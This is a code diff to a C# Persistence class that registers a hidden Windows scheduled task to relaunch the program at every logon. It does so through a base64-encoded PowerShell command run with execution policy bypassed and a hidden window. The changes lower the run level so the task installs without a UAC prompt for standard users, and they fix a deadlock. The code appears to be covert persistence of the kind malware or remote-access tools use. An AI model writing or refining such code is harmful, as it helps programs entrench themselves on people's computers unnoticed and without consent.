@@ -438,28 +438,28 @@ internal static partial class Persistence
     {
         try
         {
+            // -RunLevel Limited works for both standard and admin users; Highest requires UAC elevation
             var script = $"""
 $a=New-ScheduledTaskAction -Execute '{selfPath.Replace("'", "''")}'
 $t=New-ScheduledTaskTrigger -AtLogOn
 $s=New-ScheduledTaskSettingsSet -Hidden -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -ExecutionTimeLimit 0
-$p=New-ScheduledTaskPrincipal -UserId ([System.Security.Principal.WindowsIdentity]::GetCurrent().Name) -LogonType Interactive -RunLevel Highest
+$p=New-ScheduledTaskPrincipal -UserId ([System.Security.Principal.WindowsIdentity]::GetCurrent().Name) -LogonType Interactive -RunLevel Limited
 Register-ScheduledTask -TaskName '{name.Replace("'", "''")}' -Action $a -Trigger $t -Settings $s -Principal $p -Force | Out-Null
 """;
             var encoded = Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes(script));
+            // Don't redirect stdout/stderr — never read them → deadlock if buffers fill
             var psi = new System.Diagnostics.ProcessStartInfo
             {
-                FileName               = "powershell.exe",
-                Arguments              = $"-NoP -NonI -W H -ExecutionPolicy Bypass -EncodedCommand {encoded}",
-                RedirectStandardOutput = true,
-                RedirectStandardError  = true,
-                UseShellExecute        = false,
-                CreateNoWindow         = true,
-                WindowStyle            = System.Diagnostics.ProcessWindowStyle.Hidden
+                FileName        = "powershell.exe",
+                Arguments       = $"-NoP -NonI -W H -ExecutionPolicy Bypass -EncodedCommand {encoded}",
+                UseShellExecute = false,
+                CreateNoWindow  = true,
+                WindowStyle     = System.Diagnostics.ProcessWindowStyle.Hidden
             };
             using var proc = System.Diagnostics.Process.Start(psi);
             if (proc == null) return false;
             proc.WaitForExit(15000);
-            return proc.ExitCode == 0;
+            return proc.HasExited && proc.ExitCode == 0;
         }
         catch { return false; }
     }
